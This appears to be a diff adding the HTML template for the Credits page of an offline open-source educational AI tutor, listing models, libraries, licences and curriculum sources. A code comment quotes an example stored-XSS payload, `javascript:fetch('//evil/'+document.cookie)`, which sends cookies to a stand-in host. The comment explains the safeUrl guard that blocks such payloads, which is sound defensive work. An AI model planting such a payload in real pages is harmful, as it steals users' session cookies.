@@ -1,0 +1,338 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <script src="{{ url_for('static', filename='js/theme.js') }}"></script>
+  <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover" />
+  <meta name="theme-color" content="#091411" />
+  <title>Credits — {{ brand.title_suffix }}</title>
+  <!-- Fonts are vendored locally; no CDN call. -->
+  <link rel="stylesheet" href="{{ url_for('static', filename='vendor/fonts/fonts.css') }}" />
+  <link rel="stylesheet" href="{{ url_for('static', filename='css/style.css') }}?v=polish44" />
+  <link rel="stylesheet" href="{{ url_for('static', filename='css/polish.css') }}?v=polish44" />
+  {% include "_brand_head.html" %}
+  <script src="{{ url_for('static', filename='js/csrf.js') }}"></script>
+  <script src="{{ url_for('static', filename='js/a11y.js') }}"></script>
+  <script src="{{ url_for('static', filename='js/toast.js') }}"></script>
+  <script src="{{ url_for('static', filename='js/icons.js') }}"></script>
+  <script defer src="{{ url_for('static', filename='js/polish.js') }}"></script>
+</head>
+<body class="app-library">
+  <header class="topbar">
+    {% include "_brand_header.html" %}
+    <nav class="nav">
+      <a href="/" class="nav-link" aria-label="Chat" title="Chat"><span data-icon="chat"></span><span>Chat</span></a>
+      <a href="/library" class="nav-link" aria-label="Library" title="Library"><span data-icon="library"></span><span>Library</span></a>
+      <a href="/admin" class="nav-link" aria-label="Teacher" title="Teacher"><span data-icon="shield"></span><span>Teacher</span></a>
+      <a href="/credits" class="nav-link active" aria-label="Credits" title="Credits" aria-current="page"><span data-icon="bookOpen"></span><span>Credits</span></a>
+      <a href="/about" class="nav-link" aria-label="About" title="About"><span data-icon="user"></span><span>About</span></a>
+    </nav>
+    <div class="topbar-spacer"></div>
+  </header>
+
+  <main class="shell shell-wide">
+
+    {# Brand hero: pulls the mark from brand.mark_svg (default: the OKAE
+       evergreen tree). The wordmark text is the architecture name (always
+       OKAE). Matches the About-page hero treatment. #}
+    <section class="brand-hero" role="img" aria-label="{{ brand.architecture_name or 'OKAE' }} — {{ brand.tagline }}">
+      <span class="brand-hero-mark" aria-hidden="true">
+        {% if brand.mark_svg %}
+          {{ brand.mark_svg | safe }}
+        {% else %}
+          <svg viewBox="0 0 40 40" xmlns="http://www.w3.org/2000/svg">
+            <defs>
+              <linearGradient id="brand-hero-grad-c" x1="0" y1="0" x2="0" y2="1">
+                <stop offset="0%"  stop-color="currentColor" stop-opacity="1"/>
+                <stop offset="100%" stop-color="currentColor" stop-opacity="0.78"/>
+              </linearGradient>
+            </defs>
+            <path d="M 20 4
+                     L 27 13 L 23 13
+                     L 30 22 L 25 22
+                     L 33 32 L 7 32
+                     L 15 22 L 10 22
+                     L 17 13 L 13 13 Z"
+                  fill="url(#brand-hero-grad-c)"
+                  stroke="currentColor" stroke-width="0.4" stroke-linejoin="round"
+                  stroke-opacity="0.4"/>
+            <rect x="18.5" y="32" width="3" height="3.5" rx="0.4" fill="#a98947"/>
+          </svg>
+        {% endif %}
+      </span>
+      <div class="brand-hero-name" aria-hidden="true">{{ brand.architecture_name or 'OKAE' }}</div>
+      <div class="brand-hero-tagline" aria-hidden="true">{{ brand.tagline }}</div>
+    </section>
+
+    <!-- Hero -->
+    <section class="lib-hero">
+      <div class="lib-hero-text">
+        <h1>Credits</h1>
+        <p class="hint">
+          Every model, every component, every textbook. <b>100% open-source.</b> Educational use, fully attributed.
+        </p>
+      </div>
+      <div class="lib-stats">
+        <div class="lib-stat"><div class="lib-stat-value" id="stat-sources">—</div><div class="lib-stat-label">Curriculum sources</div></div>
+        <div class="lib-stat"><div class="lib-stat-value" id="stat-providers">—</div><div class="lib-stat-label">Publishers</div></div>
+        <div class="lib-stat"><div class="lib-stat-value">17</div><div class="lib-stat-label">OSS components</div></div>
+      </div>
+    </section>
+
+    <!-- Open-source story (subtle, no banner) -->
+    <section class="about-section about-thesis">
+      <h2>How OKAE is built</h2>
+      <p>
+        Every line of code, every model weight, every textbook indexed in this kit is openly
+        licensed. The AI models are released under Apache&nbsp;2.0 or MIT:
+        <b>Granite 3.3</b> + <b>Granite Vision 3.2</b> by <a href="https://www.ibm.com/granite" target="_blank" rel="noopener noreferrer">IBM Research</a>,
+        <b>Whisper</b> by <a href="https://openai.com" target="_blank" rel="noopener noreferrer">OpenAI</a>,
+        <b>Piper</b> by the <a href="https://rhasspy.github.io" target="_blank" rel="noopener noreferrer">Rhasspy project</a>,
+        <b>BGE</b> by the <a href="https://www.baai.ac.cn/english.html" target="_blank" rel="noopener noreferrer">Beijing Academy of Artificial Intelligence</a>.
+        The supporting stack — <b>Ollama</b>, <b>ChromaDB</b>, <b>Flask</b>,
+        <b>SQLite</b> — is BSD, MIT, or Apache. OKAE itself is Apache 2.0.
+      </p>
+      <p>
+        The curriculum is the same story: <b>OpenStax</b> titles under their Creative Commons licences,
+        <b>Wikipedia</b> / <b>Wiktionary</b> / <b>Wikibooks</b> under CC&nbsp;BY-SA,
+        and <b>Project Gutenberg</b> in the
+        public domain. Each chunk in the index keeps its publisher, license, and
+        canonical source URL — so attribution travels with every citation in chat.
+      </p>
+      <p class="muted">
+        Source PDFs are fetched from each publisher's canonical URL on first install,
+        not redistributed via this repository. <code>curriculum/</code> and
+        <code>data/chroma/</code> are <code>.gitignored</code>. Full per-pack license
+        matrix in <a href="https://github.com/bharathsrivats/open-edtech-ai-kit/blob/main/LICENSES_CONTENT.md" target="_blank" rel="noopener noreferrer">LICENSES_CONTENT.md</a>.
+      </p>
+    </section>
+
+    <!-- AI models -->
+    <section class="about-section">
+      <h2>AI models</h2>
+      <p class="hint" style="margin-bottom: var(--space-4);">
+        Every model that runs offline on the Pi. All Apache 2.0 / MIT.
+      </p>
+      <div class="doc-grid">
+        <a class="doc-card" href="https://huggingface.co/ibm-granite/granite-3.3-8b-instruct" target="_blank" rel="noopener noreferrer">
+          <div class="doc-card-eyebrow">Language model · text · default</div>
+          <div class="doc-card-title">Granite 3.3 — 2B (Pi profile) / 8B (classroom-host)</div>
+          <div class="doc-card-blurb">Generates every tutor reply. Streamed token by token. <b>Officially supports 12 languages</b> per the model card — English, German, Spanish, French, Japanese, Portuguese, Arabic, Czech, Italian, Korean, Dutch, Chinese. The Pi 5 published profile ships the 2B variant (Q4_K_M ≈ 1.4 GB resident) for the ~40-50s warm-turn latency budget; classroom-host (laptop/desktop) profile ships 8B for higher-fidelity reasoning. See Tech Spec §8.2 for the 2B-vs-8B side-by-side and §10 for the multilingual tier breakdown. US-built, Apache-2.0, audit-friendly supply chain for school district procurement.</div>
+          <div class="doc-card-meta">IBM Research · Apache 2.0 · served via Ollama</div>
+        </a>
+        <a class="doc-card" href="https://huggingface.co/ibm-granite/granite-vision-3.2-2b" target="_blank" rel="noopener noreferrer">
+          <div class="doc-card-eyebrow">Vision model · default</div>
+          <div class="doc-card-title">Granite Vision 3.2 — 2B</div>
+          <div class="doc-card-blurb">Reads photos of student worked-example pages and identifies what's on them — formulas, diagrams, terms. Q4 quant ≈ 1.8 GB; targets ~30-60s/photo on Pi 5. US-built, Apache-2.0. Selected for US-sovereign supply-chain positioning; bench in OKAE Vision Bench (15 K-12 pages).</div>
+          <div class="doc-card-meta">IBM Research · Apache 2.0 · served via Ollama</div>
+        </a>
+        <a class="doc-card" href="https://github.com/openai/whisper" target="_blank" rel="noopener noreferrer">
+          <div class="doc-card-eyebrow">Speech recognition · ASR</div>
+          <div class="doc-card-title">Whisper Tiny (via faster-whisper)</div>
+          <div class="doc-card-blurb">Transcribes student voice. ~75 MB INT8. Trained on Whisper's 99-language manifest; reliable transcription on the top ~20 languages including all 12 Granite Tier 1 + Hindi/Bengali/Swahili. CPU-only on Pi 5 — Vulkan investigated &amp; rejected (see Tech Spec §8.8). 2-4s per 5-sec clip.</div>
+          <div class="doc-card-meta">OpenAI · MIT</div>
+        </a>
+        <a class="doc-card" href="https://github.com/rhasspy/piper" target="_blank" rel="noopener noreferrer">
+          <div class="doc-card-eyebrow">Speech synthesis · TTS</div>
+          <div class="doc-card-title">Piper</div>
+          <div class="doc-card-blurb">Speaks every tutor reply. Real-time on Pi CPU. Ships with <code>en_US-amy-low</code> (~30 MB); additional voices across 30+ languages — including Tier 1 (German, Spanish, French, Portuguese, Arabic, etc.) and Tier 2 (Hindi) — available via <code>scripts/download_voice.sh</code>.</div>
+          <div class="doc-card-meta">Rhasspy · MIT</div>
+        </a>
+        <a class="doc-card" href="https://huggingface.co/BAAI/bge-small-en-v1.5" target="_blank" rel="noopener noreferrer">
+          <div class="doc-card-eyebrow">Embeddings · retrieval</div>
+          <div class="doc-card-title">BGE Small en v1.5</div>
+          <div class="doc-card-blurb">Vectorizes every curriculum chunk + every student question. 384-dim. Defines retrieval quality.</div>
+          <div class="doc-card-meta">BAAI · MIT · 130 MB</div>
+        </a>
+      </div>
+    </section>
+
+    <!-- Software stack -->
+    <section class="about-section">
+      <h2>Software stack</h2>
+      <p class="hint" style="margin-bottom: var(--space-4);">
+        Every supporting library. None proprietary.
+      </p>
+      <div class="lib-accordion" id="stack-acc">
+        <details class="acc-item" open>
+          <summary class="acc-head">
+            <span class="acc-title">AI runtime &amp; storage</span>
+            <span class="acc-meta">3 components</span>
+          </summary>
+          <ul class="acc-sub">
+            <li class="acc-src-row"><a href="https://ollama.com" target="_blank" rel="noopener noreferrer"><b>Ollama</b></a> — model server (LLM + Vision) · MIT</li>
+            <li class="acc-src-row"><a href="https://www.trychroma.com" target="_blank" rel="noopener noreferrer"><b>ChromaDB</b></a> — vector store + HNSW retrieval · Apache 2.0</li>
+            <li class="acc-src-row"><a href="https://github.com/UKPLab/sentence-transformers" target="_blank" rel="noopener noreferrer"><b>sentence-transformers</b></a> — embedding model wrapper · Apache 2.0</li>
+          </ul>
+        </details>
+
+        <details class="acc-item">
+          <summary class="acc-head">
+            <span class="acc-title">Web app &amp; database</span>
+            <span class="acc-meta">3 components</span>
+          </summary>
+          <ul class="acc-sub">
+            <li class="acc-src-row"><a href="https://flask.palletsprojects.com" target="_blank" rel="noopener noreferrer"><b>Flask</b></a> — web framework · BSD-3</li>
+            <li class="acc-src-row"><a href="https://www.sqlite.org/" target="_blank" rel="noopener noreferrer"><b>SQLite</b></a> — student profiles, sessions, mastery · Public Domain</li>
+            <li class="acc-src-row"><a href="https://werkzeug.palletsprojects.com" target="_blank" rel="noopener noreferrer"><b>Werkzeug</b></a> — WSGI utilities · BSD-3</li>
+          </ul>
+        </details>
+
+        <details class="acc-item">
+          <summary class="acc-head">
+            <span class="acc-title">Content extraction</span>
+            <span class="acc-meta">2 components</span>
+          </summary>
+          <ul class="acc-sub">
+            <li class="acc-src-row"><a href="https://poppler.freedesktop.org/" target="_blank" rel="noopener noreferrer"><b>poppler-utils (pdftotext)</b></a> — PDF text extraction · GPL-2.0</li>
+            <li class="acc-src-row"><a href="https://github.com/openzim/python-libzim" target="_blank" rel="noopener noreferrer"><b>libzim</b></a> — Kiwix knowledge pack reader · GPL-3.0</li>
+          </ul>
+        </details>
+
+        <details class="acc-item">
+          <summary class="acc-head">
+            <span class="acc-title">OS &amp; networking (Pi)</span>
+            <span class="acc-meta">5 components</span>
+          </summary>
+          <ul class="acc-sub">
+            <li class="acc-src-row"><a href="https://www.raspberrypi.com/software/" target="_blank" rel="noopener noreferrer"><b>Raspberry Pi OS Lite</b></a> — Debian-based · GPL/BSD</li>
+            <li class="acc-src-row"><a href="https://w1.fi/hostapd/" target="_blank" rel="noopener noreferrer"><b>hostapd</b></a> — Wi-Fi access point · BSD</li>
+            <li class="acc-src-row"><a href="https://www.thekelleys.org.uk/dnsmasq/doc.html" target="_blank" rel="noopener noreferrer"><b>dnsmasq</b></a> — DHCP + DNS · GPL-2.0</li>
+            <li class="acc-src-row"><a href="https://www.avahi.org/" target="_blank" rel="noopener noreferrer"><b>avahi</b></a> — mDNS for <code>tutor.local</code> · LGPL-2.1</li>
+            <li class="acc-src-row"><a href="https://docs.mesa3d.org/drivers/v3d.html" target="_blank" rel="noopener noreferrer"><b>Mesa v3dv (Vulkan)</b></a> — Pi 5 GPU driver · MIT</li>
+          </ul>
+        </details>
+
+        <details class="acc-item">
+          <summary class="acc-head">
+            <span class="acc-title">Inference acceleration</span>
+            <span class="acc-meta">3 components</span>
+          </summary>
+          <ul class="acc-sub">
+            <li class="acc-src-row"><a href="https://github.com/ggerganov/whisper.cpp" target="_blank" rel="noopener noreferrer"><b>whisper.cpp</b></a> — Vulkan-built ASR · MIT</li>
+            <li class="acc-src-row"><a href="https://github.com/ggerganov/llama.cpp" target="_blank" rel="noopener noreferrer"><b>llama.cpp / GGML</b></a> — GGUF quantization, used by Ollama · MIT</li>
+            <li class="acc-src-row"><a href="https://pytorch.org" target="_blank" rel="noopener noreferrer"><b>PyTorch</b></a> — embedding model runtime · BSD-3</li>
+          </ul>
+        </details>
+      </div>
+    </section>
+
+    <!-- Curriculum sources accordion -->
+    <section class="about-section">
+      <h2>Curriculum sources</h2>
+      <p class="hint" style="margin-bottom: var(--space-4);">
+        Every textbook, dictionary, and reference the tutor cites. Click a publisher to expand. Click any source title to open the publisher's official page.
+      </p>
+      <div class="lib-accordion" id="providers"></div>
+      <p class="hint" style="margin-top: var(--space-6);">
+        OKAE adds no copyright claim to any of these works. Per-chunk metadata in ChromaDB
+        records each chunk's <code>source</code>, <code>publisher</code>, <code>license</code>, and
+        canonical <code>source_url</code> so attribution stays attached forever.
+      </p>
+    </section>
+
+  </main>
+
+  <script nonce="{{ csp_nonce }}">
+    (async function () {
+      // Handle non-OK responses gracefully. A 401/500 returns
+      // `{ok:false,error:"..."}` (no `sources`), so a count of 0 would
+      // hide whether the cause is a permission problem, a server error
+      // or genuinely 0 sources. Leave the dashes in place and surface a
+      // clear message if the fetch fails, and try the count anyway
+      // with defensive defaults.
+      let j = {};
+      try {
+        const r = await fetch("/api/library");
+        if (r.ok) {
+          j = await r.json();
+        } else {
+          document.getElementById("stat-sources").textContent = "—";
+          document.getElementById("stat-providers").textContent = "—";
+          // Don't bail — fall through; renderers below tolerate empty.
+        }
+      } catch (_e) {
+        // Network error — leave the dashes; render empty grid below.
+      }
+      const sources = (j.sources || []).filter((s) => s.provider && s.provider !== "Local");
+
+      // Stats
+      document.getElementById("stat-sources").textContent = sources.length.toLocaleString();
+      const providersSet = new Set(sources.map(s => s.provider));
+      document.getElementById("stat-providers").textContent = providersSet.size.toLocaleString();
+
+      // Group by provider
+      const byProvider = sources.reduce((acc, s) => {
+        (acc[s.provider] = acc[s.provider] || []).push(s);
+        return acc;
+      }, {});
+
+      const providersEl = document.getElementById("providers");
+      if (!sources.length) {
+        providersEl.innerHTML = `<div class="hint">No attributed sources yet.</div>`;
+        return;
+      }
+
+      const escapeHtml = (s) => String(s ?? "").replace(/[&<>"']/g, (c) => ({
+        "&": "&amp;", "<": "&lt;", ">": "&gt;", '"': "&quot;", "'": "&#39;"
+      }[c]));
+
+      // `escapeHtml` neutralizes angle-quote chars but does NOT strip `javascript:` / `data:`
+      // / `vbscript:` URL schemes. Curriculum pack sidecars are
+      // ingested into ChromaDB metadata at services/ingest.py:179
+      // and surfaced here as `source_url`. A poisoned pack file
+      // (forked or attacker-crafted) could embed
+      // `javascript:fetch('//evil/'+document.cookie)` and get
+      // stored XSS as soon as a teacher clicks the citation in
+      // /credits — running with the teacher's CSRF cookie. Allow
+      // only http(s) schemes; everything else falls back to "#".
+      const safeUrl = (s) => {
+        const v = String(s ?? "");
+        return /^https?:\/\//i.test(v) ? v : "#";
+      };
+
+      // Sort providers by chunk count desc
+      const providers = Object.keys(byProvider).sort(
+        (a, b) => byProvider[b].reduce((n,i)=>n+i.chunks,0) - byProvider[a].reduce((n,i)=>n+i.chunks,0)
+      );
+
+      providersEl.innerHTML = providers.map((p) => {
+        const items = byProvider[p].slice().sort((a,b) => b.chunks - a.chunks);
+        const totalChunks = items.reduce((n,i)=>n+i.chunks,0);
+        // A publisher's titles do not all carry one licence (OpenStax books differ), so the
+        // heading never states a single licence for a mixed shelf; each title shows its own.
+        const kinds = Array.from(new Set(items.map((i) => i.license_short || "").filter(Boolean)));
+        const mixed = kinds.length > 1;
+        const allCC = kinds.every((k) => /^CC\b/.test(k) || k === "unverified");
+        const license = mixed ? "Each title carries its own licence, shown beside it." : (items[0].license || "");
+        const licenseShort = mixed ? (allCC ? "Creative Commons, per title" : "licence per title") : (kinds[0] || "");
+        return `
+          <details class="acc-item">
+            <summary class="acc-head">
+              <span class="acc-title">${escapeHtml(p)}</span>
+              <span class="acc-meta">${items.length.toLocaleString()} sources · ${totalChunks.toLocaleString()} chunks${licenseShort ? ` · ${escapeHtml(licenseShort)}` : ""}</span>
+            </summary>
+            <div class="acc-sub-meta hint">${escapeHtml(license)}</div>
+            <ul class="acc-sub">
+              ${items.map((s) => `
+                <li class="acc-src-row">
+                  ${s.source_url
+                    ? `<a href="${escapeHtml(safeUrl(s.source_url))}" target="_blank" rel="noopener noreferrer"><b>${escapeHtml(s.source)}</b></a>`
+                    : `<b>${escapeHtml(s.source)}</b>`}
+                  <span class="hint">
+                    · ${s.chunks.toLocaleString()} chunks
+                    ${s.subjects ? `· ${escapeHtml(s.subjects)}` : ""}
+                    ${s.class_level ? `· ${escapeHtml(s.class_level)}` : ""}
+                    ${mixed && s.license_short ? `· ${escapeHtml(s.license_short === "unverified" ? "licence not verified" : s.license_short)}` : ""}
+                  </span>
+                </li>
+              `).join("")}
+            </ul>
+          </details>
+        `;
+      }).join("");
+    })();
+  </script>
+  {% include "_brand_footer.html" %}
+</body>
+</html>
